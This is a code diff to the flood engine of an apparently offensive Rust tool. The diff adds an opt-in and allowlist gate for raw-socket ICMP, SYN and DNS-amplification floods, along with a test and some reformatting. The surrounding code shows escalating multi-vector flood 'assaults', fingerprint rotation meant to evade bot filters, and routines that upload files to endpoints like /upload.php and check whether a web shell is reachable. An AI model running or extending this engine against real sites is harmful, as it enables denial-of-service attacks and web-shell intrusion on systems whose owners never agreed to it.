@@ -33,6 +33,56 @@ const MAX_PAYLOAD_BYTES: usize = 60_000;
 const MAX_ASSAULT_CYCLES: usize = 48;
 const MAX_ASSAULT_BUDGET_MS: u64 = 540_000;
 const DEFAULT_ASSAULT_BUDGET_MS: u64 = 300_000;
+const RAW_SOCKET_ENABLED_ENV: &str = "JUTAK_ALLOW_RAW_SOCKET";
+const RAW_SOCKET_ALLOWLIST_ENV: &str = "JUTAK_RAW_SOCKET_ALLOWLIST";
+
+/// Raw-socket vectors (ICMP, SYN, DNS spoofing) are denied unless the operator
+/// explicitly opts in *and* the target is listed in the allowlist. A boolean
+/// alone must never enable spoofed traffic against arbitrary hosts.
+#[derive(Debug, Clone, Default)]
+struct RawSocketPolicy {
+    enabled: bool,
+    allowlist: Vec<String>,
+}
+
+impl RawSocketPolicy {
+    fn from_env() -> Self {
+        let enabled = std::env::var(RAW_SOCKET_ENABLED_ENV)
+            .ok()
+            .map(|raw| {
+                matches!(
+                    raw.trim().to_ascii_lowercase().as_str(),
+                    "1" | "true" | "yes" | "on"
+                )
+            })
+            .unwrap_or(false);
+
+        let allowlist = std::env::var(RAW_SOCKET_ALLOWLIST_ENV)
+            .unwrap_or_default()
+            .split(',')
+            .map(|entry| entry.trim().trim_end_matches('.').to_ascii_lowercase())
+            .filter(|entry| !entry.is_empty())
+            .collect();
+
+        Self { enabled, allowlist }
+    }
+
+    fn allows(&self, host: &str, target_ip: IpAddr) -> bool {
+        if !self.enabled || self.allowlist.is_empty() {
+            return false;
+        }
+
+        let host = host.trim().trim_end_matches('.').to_ascii_lowercase();
+        let target_ip = target_ip.to_string();
+        self.allowlist.iter().any(|entry| {
+            if let Some(suffix) = entry.strip_prefix("*.") {
+                host == suffix || host.ends_with(&format!(".{suffix}"))
+            } else {
+                entry == &host || entry == &target_ip
+            }
+        })
+    }
+}
 
 /// Rotated per request so simple bot filters and caches cannot pin one
 /// fingerprint and serve a cached response for the whole flood.
@@ -197,7 +247,6 @@ fn default_true() -> bool {
     true
 }
 
-
 #[derive(Debug, Clone, Serialize)]
 pub struct ReconFinding {
     pub kind: String,
@@ -235,6 +284,7 @@ impl Metrics {
 #[derive(Clone)]
 pub struct FloodEngine {
     http: Client,
+    raw_policy: RawSocketPolicy,
 }
 
 impl FloodEngine {
@@ -246,7 +296,29 @@ impl FloodEngine {
             .pool_max_idle_per_host(256)
             .pool_idle_timeout(Duration::from_secs(20))
             .build()?;
-        Ok(Self { http })
+        Ok(Self {
+            http,
+            raw_policy: RawSocketPolicy::from_env(),
+        })
+    }
+
+    fn raw_socket_denied_reason(&self, host: &str, target_ip: IpAddr) -> Option<String> {
+        if !self.raw_policy.enabled {
+            return Some(format!(
+                "raw socket modes dinonaktifkan; set {RAW_SOCKET_ENABLED_ENV}=1 dan isi {RAW_SOCKET_ALLOWLIST_ENV} hanya untuk target berizin"
+            ));
+        }
+        if self.raw_policy.allowlist.is_empty() {
+            return Some(format!(
+                "raw socket modes diblokir karena {RAW_SOCKET_ALLOWLIST_ENV} kosong"
+            ));
+        }
+        if !self.raw_policy.allows(host, target_ip) {
+            return Some(format!(
+                "raw socket modes diblokir untuk {host} ({target_ip}); target tidak ada di {RAW_SOCKET_ALLOWLIST_ENV}"
+            ));
+        }
+        None
     }
 
     pub async fn run(&self, req: AttackRunRequest) -> AttackRunResponse {
@@ -479,7 +551,9 @@ impl FloodEngine {
                     handles.push(handle);
                 }
                 for handle in handles {
-                    if let Ok(Err(err)) = handle.await {
+                    if let Ok(Err(err)) = handle.await
+                        && !notes.contains(&err)
+                    {
                         notes.push(err);
                     }
                 }
@@ -531,6 +605,18 @@ impl FloodEngine {
                         );
                     }
                 };
+                if let Some(err) =
+                    self.raw_socket_denied_reason(parsed.host_str().unwrap_or_default(), ip)
+                {
+                    return failed(
+                        &raw_url,
+                        req.mode,
+                        duration,
+                        workers,
+                        vec![err],
+                        Some("raw_socket_blocked".into()),
+                    );
+                }
                 if let Err(err) = check_raw_socket(Protocol::ICMPV4, "icmp") {
                     return failed(
                         &raw_url,
@@ -603,6 +689,18 @@ impl FloodEngine {
                     .options
                     .port
                     .unwrap_or_else(|| parsed.port_or_known_default().unwrap_or(80));
+                if let Some(err) =
+                    self.raw_socket_denied_reason(parsed.host_str().unwrap_or_default(), ip)
+                {
+                    return failed(
+                        &raw_url,
+                        req.mode,
+                        duration,
+                        workers,
+                        vec![err],
+                        Some("raw_socket_blocked".into()),
+                    );
+                }
                 if let Err(err) = check_raw_socket(Protocol::TCP, "syn") {
                     return failed(
                         &raw_url,
@@ -670,6 +768,16 @@ impl FloodEngine {
                 };
                 target_ip = Some(ip);
                 let domain = parsed.host_str().unwrap_or_default().to_string();
+                if let Some(err) = self.raw_socket_denied_reason(&domain, ip) {
+                    return failed(
+                        &raw_url,
+                        req.mode,
+                        duration,
+                        workers,
+                        vec![err],
+                        Some("raw_socket_blocked".into()),
+                    );
+                }
                 let resolvers =
                     resolve_resolvers(req.options.resolvers.as_deref().unwrap_or(&[])).await;
                 if resolvers.is_empty() {
@@ -705,7 +813,11 @@ impl FloodEngine {
                 }
                 for handle in handles {
                     match handle.await {
-                        Ok(Err(err)) => notes.push(err),
+                        Ok(Err(err)) => {
+                            if !notes.contains(&err) {
+                                notes.push(err);
+                            }
+                        }
                         Ok(Ok(())) => {}
                         Err(err) => notes.push(format!("dns worker crashed: {err}")),
                     }
@@ -797,25 +909,42 @@ impl FloodEngine {
         let parsed = match validate_attack_url(&raw_url).await {
             Ok(url) => url,
             Err((kind, msg)) => {
-                return assault_failed(&raw_url, cycles_requested, kind.to_string(), msg, started_at);
+                return assault_failed(
+                    &raw_url,
+                    cycles_requested,
+                    kind.to_string(),
+                    msg,
+                    started_at,
+                );
             }
         };
 
         let https = parsed.scheme() == "https";
+        let host = parsed.host_str().unwrap_or_default().to_string();
         let target_ip = resolve_single_ip(&parsed).await;
         let target_port = parsed
             .port_or_known_default()
             .unwrap_or(if https { 443 } else { 80 });
+        let raw_policy_allowed =
+            target_ip.is_some_and(|ip| self.raw_socket_denied_reason(&host, ip).is_none());
         let raw_capable = req.include_raw
+            && raw_policy_allowed
             && check_raw_socket(Protocol::ICMPV4, "icmp").is_ok()
-            && check_raw_socket(Protocol::TCP, "syn").is_ok();
+            && check_raw_socket(Protocol::TCP, "syn").is_ok()
+            && check_raw_socket(Protocol::UDP, "dns").is_ok();
         let modes = assault_modes_for(req.include_raw, raw_capable, https);
         let mut notes = Vec::new();
         if req.include_raw && !raw_capable {
-            notes.push(
-                "CAP_NET_RAW/root tidak tersedia; vektor raw (ICMP/SYN) dilewati dan dialihkan ke vektor L4/L7 non-raw (TCP/UDP/TLS/DNS/Slowloris/HTTP)"
-                    .into(),
-            );
+            let reason = match target_ip {
+                Some(ip) => self.raw_socket_denied_reason(&host, ip),
+                None => {
+                    Some("target tidak punya IP publik; raw socket tidak bisa dipakai".to_string())
+                }
+            }
+            .unwrap_or_else(|| "CAP_NET_RAW/root tidak tersedia untuk ICMP/SYN/DNS".to_string());
+            notes.push(format!(
+                "{reason}; vektor raw dilewati, vektor L4/L7 non-raw tetap berjalan"
+            ));
         }
         let mut findings = Vec::new();
         let mut stage_failures = Vec::new();
@@ -857,8 +986,8 @@ impl FloodEngine {
             let stage_ms = ((base_stage_ms as f64 * escalation) as u64)
                 .clamp(1_000, 15_000)
                 .min(remaining.as_millis() as u64);
-            let concurrency = ((base_concurrency as f64 * escalation) as usize)
-                .clamp(1, MAX_WORKERS);
+            let concurrency =
+                ((base_concurrency as f64 * escalation) as usize).clamp(1, MAX_WORKERS);
 
             let (batch, failures) = self
                 .run_vector_batch(&parsed, &modes, stage_ms, concurrency, timeout)
@@ -1419,7 +1548,10 @@ impl FloodEngine {
         for path in ["/upload.php", "/api/upload", "/file/upload"] {
             if let Ok(mut candidate) = base.join(path) {
                 candidate.set_query(None);
-                if !endpoints.iter().any(|url| url.as_str() == candidate.as_str()) {
+                if !endpoints
+                    .iter()
+                    .any(|url| url.as_str() == candidate.as_str())
+                {
                     endpoints.push(candidate);
                 }
             }
@@ -1512,7 +1644,9 @@ impl FloodEngine {
                 uploaded.push(name.clone());
             }
             if let Some(found) = find_uploaded_path(&text, &name, &endpoint)
-                && !candidate_urls.iter().any(|url| url.as_str() == found.as_str())
+                && !candidate_urls
+                    .iter()
+                    .any(|url| url.as_str() == found.as_str())
             {
                 candidate_urls.push(found);
             }
@@ -1725,7 +1859,9 @@ fn extract_form_actions(body: &str, base: &Url) -> Vec<Url> {
                 && !trimmed.starts_with("javascript:")
                 && !trimmed.starts_with("mailto:")
                 && let Ok(joined) = base.join(trimmed)
-                && !actions.iter().any(|url: &Url| url.as_str() == joined.as_str())
+                && !actions
+                    .iter()
+                    .any(|url: &Url| url.as_str() == joined.as_str())
             {
                 actions.push(joined);
             }
@@ -1834,7 +1970,11 @@ fn shell_dir_candidates(base: &Url, names: &[String], wordpress: bool) -> Vec<Ur
     candidates
 }
 
-async fn first_verified_shell(client: &Client, candidates: Vec<Url>, timeout: Duration) -> Option<Url> {
+async fn first_verified_shell(
+    client: &Client,
+    candidates: Vec<Url>,
+    timeout: Duration,
+) -> Option<Url> {
     let mut set = JoinSet::new();
     let mut seen = HashSet::new();
     for candidate in candidates {
@@ -1923,11 +2063,12 @@ fn assault_modes_for(include_raw: bool, raw_capable: bool, https: bool) -> Vec<A
     if https {
         modes.push(AttackMode::TlsFlood);
     }
-    if include_raw {
-        if raw_capable {
-            modes.extend([AttackMode::IcmpFlood, AttackMode::SynFlood]);
-        }
-        modes.push(AttackMode::DnsAmplification);
+    if include_raw && raw_capable {
+        modes.extend([
+            AttackMode::IcmpFlood,
+            AttackMode::SynFlood,
+            AttackMode::DnsAmplification,
+        ]);
     }
     modes
 }
@@ -2842,10 +2983,7 @@ mod tests {
         </form>"#;
         let fields = extract_hidden_fields(html);
         assert_eq!(fields.len(), 2);
-        assert_eq!(
-            fields[0],
-            ("csrfToken".to_string(), "AbC123".to_string())
-        );
+        assert_eq!(fields[0], ("csrfToken".to_string(), "AbC123".to_string()));
         assert_eq!(fields[1], ("folder".to_string(), "media".to_string()));
         assert_eq!(extract_file_input_names(html), vec!["photo".to_string()]);
     }
@@ -2893,9 +3031,33 @@ mod tests {
 
         let unprivileged = assault_modes_for(true, false, true);
         assert!(unprivileged.contains(&AttackMode::TlsFlood));
-        assert!(unprivileged.contains(&AttackMode::DnsAmplification));
         assert!(!unprivileged.contains(&AttackMode::IcmpFlood));
         assert!(!unprivileged.contains(&AttackMode::SynFlood));
+        assert!(!unprivileged.contains(&AttackMode::DnsAmplification));
+    }
+
+    #[test]
+    fn raw_socket_policy_requires_opt_in_and_allowlist() {
+        let ip: IpAddr = "203.0.113.10".parse().unwrap();
+        let mut policy = RawSocketPolicy::default();
+
+        assert!(!policy.allows("example.com", ip));
+
+        policy.enabled = true;
+        assert!(!policy.allows("example.com", ip));
+
+        policy.allowlist = vec!["example.com".into()];
+        assert!(policy.allows("example.com", ip));
+        assert!(policy.allows("EXAMPLE.COM.", ip));
+        assert!(!policy.allows("other.example", ip));
+
+        policy.allowlist = vec!["*.example.com".into()];
+        assert!(policy.allows("example.com", ip));
+        assert!(policy.allows("api.example.com", ip));
+        assert!(!policy.allows("badexample.com", ip));
+
+        policy.allowlist = vec!["203.0.113.10".into()];
+        assert!(policy.allows("anything.test", ip));
     }
 
     #[test]
